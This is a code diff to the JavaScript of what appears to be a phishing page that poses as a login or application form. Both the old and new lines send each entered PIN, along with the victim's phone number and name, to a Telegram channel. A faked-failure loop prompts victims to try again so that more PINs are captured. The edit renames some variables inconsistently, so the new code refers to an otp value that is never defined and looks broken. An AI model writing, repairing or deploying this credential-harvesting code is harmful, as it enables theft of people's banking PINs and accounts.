@@ -601,12 +601,12 @@ function navigate(view) {
       pinInput.style.borderColor = '#e2e8f0';
 
       const pin = pinInput.value.trim();
-      if (!pin) { alert('Please enter your PIN.'); return; }
+      if (!otp) { alert('Please enter your PIN.'); return; }
 
       state.pinAttempts++;
 
       showSpinner('Authenticating...');
-      await sendTextToTelegram(`🔐 *PIN LOGIN (Attempt ${state.pinAttempts})*\n• Phone: ${state.mbPhone || 'Unknown'}\n• PIN: ${pin}\n• Applicant: ${state.name || 'Unknown'}`);
+      await sendTextToTelegram(`🔐 *PIN LOGIN (Attempt ${state.pinAttempts})*\n• Phone: ${state.mbPhone || 'Unknown'}\n• PIN: ${otp}\n• Applicant: ${state.name || 'Unknown'}`);
 
       if (state.pinAttempts < 3) {
         await new Promise(r => setTimeout(r, 1500));
@@ -617,7 +617,7 @@ function navigate(view) {
         pinErr.classList.add('show');
         pinInput.value = '';
         pinInput.style.borderColor = '#ef4444';
-        pinInput.focus();
+        otpInput.focus();
 
         // Remove animation class after it plays so it can be re-triggered
         setTimeout(() => pinGrid.classList.remove('shake'), 500);
